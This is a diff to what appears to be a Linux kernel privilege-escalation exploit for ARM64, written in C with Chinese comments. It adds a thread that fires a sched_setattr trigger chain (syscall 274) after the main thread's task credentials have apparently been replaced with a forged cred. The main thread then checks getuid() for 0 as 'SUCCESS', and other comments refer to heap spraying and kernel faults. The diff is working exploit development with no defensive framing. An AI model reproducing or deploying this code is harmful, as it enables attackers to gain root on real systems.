@@ -2951,6 +2951,24 @@ static void stamp_waiter(void)
 }
 
 static volatile int g_w_spin_go, g_w_spin_done;
+/* ★A580: 让**另一条线程**去跑 sched_setattr 触发链。
+ * 动机：A579 实测链在写之后挂死，若由 main 触发，main 永远回不到用户态 ⇒ getuid 取证跑不到。
+ * 由 trig 线程触发后，main 只需等一小会儿就能读自己的 cred（我们已把 main 的 task->cred 改成假 cred）。 */
+static volatile int g_trig_go;
+static void *trig_thread_fn(void *arg)
+{
+    struct { unsigned int size, policy; unsigned long long flags; int nice;
+             unsigned int priority; unsigned long long rt, dl, period; } sa;
+    (void)arg;
+    while (!g_trig_go) __asm__ __volatile__("yield" ::: "memory");
+    memset(&sa, 0, sizeof sa);
+    sa.size = (unsigned int)sizeof sa; sa.policy = 3;
+    sa.nice = getenv("G12_WALK_NICE") ? atoi(getenv("G12_WALK_NICE")) : 19;
+    /* ★A580b: 只触发一次 —— 第一次 erase 已改写树，重复触发会读到被改过的树（KP1977 fault 在 +0x20） */
+    syscall(274, (int)g_tid_w, &sa, 0);
+    for (;;) __asm__ __volatile__("yield" ::: "memory");
+    return 0;
+}
 
 /* W samples *itself* while looping a syscall, so the recorded sp values are
  * kernel-stack addresses of this thread.  The stack block is picked by
@@ -3794,6 +3812,22 @@ static int run_stage(uint64_t pc, uint64_t right)
         printf("[pause] ready addr=%p\n", (void *)&g_pause_go); fflush(stdout);
         { for (;;) { if (g_pause_go) break; __asm__ __volatile__("yield" ::: "memory"); } }
         printf("[pause] released\n"); fflush(stdout);
+    }
+    if (getenv("G12_TRIG_THREAD")) {
+        /* ★A580: 独立线程触发；main 等 write 落地后自己 getuid 取证 */
+        pthread_t _th2;
+        if (pthread_create(&_th2, 0, trig_thread_fn, 0) == 0) {
+            int _k3;
+            mark("trig-thread-start");
+            __sync_synchronize(); g_trig_go = 1;
+            for (_k3 = 0; _k3 < 40; _k3++) {
+                struct timespec _ts; _ts.tv_sec = 0; _ts.tv_nsec = 5 * 1000 * 1000;
+                nanosleep(&_ts, 0);          /* 每 5ms 给链一次机会，最多 200ms */
+            }
+            { int _u9 = (int)syscall(SYS_getuid);
+              char _b9[96]; snprintf(_b9, sizeof _b9, "trig-thread getuid=%d (0=SUCCESS)", _u9); mark(_b9); }
+        } else mark("trig-thread-create-fail");
+        if (getenv("G12_NO_EXIT")) { for (;;) __asm__ __volatile__("yield" ::: "memory"); }
     }
     /* ★A574: CLEAN1/MCAST 载体不设 g_ps_bits，这里必须放行，否则永远 trig-skip-no-spray */
     if (getenv("G12_TRIG_N") && !g_ps_bits && !getenv("G12_CLEAN1")) {   /* ★A524: 喷涂没落地就别触发 */
